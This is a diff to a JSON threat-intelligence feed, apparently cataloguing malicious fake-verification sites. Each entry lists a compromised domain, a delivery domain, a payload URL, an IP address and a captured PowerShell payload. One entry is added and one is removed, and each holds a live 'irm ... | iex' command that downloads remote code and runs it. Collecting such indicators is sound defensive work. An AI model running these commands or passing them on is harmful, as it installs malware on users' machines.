@@ -1,5 +1,24 @@
 [
   {
+    "UrlDomain": "technology-links.com",
+    "DeliveryUrl": [
+      "fauilinga.icu"
+    ],
+    "PayloadUrl": [
+      "https://fauilinga.icu/tf68DX90Kj_yHzWT=faa14d105ca89183"
+    ],
+    "IP": [
+      "101.50.107.196"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://fauilinga[.]icu/tf68DX90Kj_yHzWT=faa14d105ca89183' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://fauilinga.icu/tf68DX90Kj_yHzWT=faa14d105ca89183"
+    ],
+    "ReportId": "cmx19np7909le0omlvh9m4rbm",
+    "ScannedAt": "2026-11-29T03:15:15.477000+00:00"
+  },
+  {
     "UrlDomain": "ahmadglass.online",
     "DeliveryUrl": [
       "cfverification.com"
@@ -7415,24 +7434,5 @@
     ],
     "ReportId": "cmwpvtv3x24da0omlegqyi3w3",
     "ScannedAt": "2026-11-21T04:02:40.528000+00:00"
-  },
-  {
-    "UrlDomain": "aphonikaudio.com",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/125d0ae4c5f1e71b"
-    ],
-    "IP": [
-      "45.13.185.40"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/125d0ae4c5f1e71b')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/125d0ae4c5f1e71b"
-    ],
-    "ReportId": "cmwpuofwl242l0oml14schfmq",
-    "ScannedAt": "2026-11-21T03:30:27.889000+00:00"
   }
 ]
